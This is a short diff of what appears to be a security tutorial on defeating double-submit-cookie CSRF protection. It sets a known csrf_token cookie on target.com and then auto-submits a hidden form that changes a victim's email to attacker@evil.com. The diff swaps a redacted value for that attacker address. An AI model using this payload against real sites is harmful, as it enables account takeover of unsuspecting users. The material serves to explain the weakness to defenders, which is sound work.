@@ -26,7 +26,7 @@ document.cookie = "csrf_token=ATTACKER_KNOWN; Domain=.target.com; Path=/";
 </script>
 <!-- 然后在攻击者站提交表单：csrf_token=ATTACKER_KNOWN（Cookie与表单一致→通过） -->
 <form action="https://target.com/api/change-email" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="attacker@evil.com">
   <input type="hidden" name="csrf_token" value="ATTACKER_KNOWN">
 </form>
 <script>document.forms[0].submit();</script>
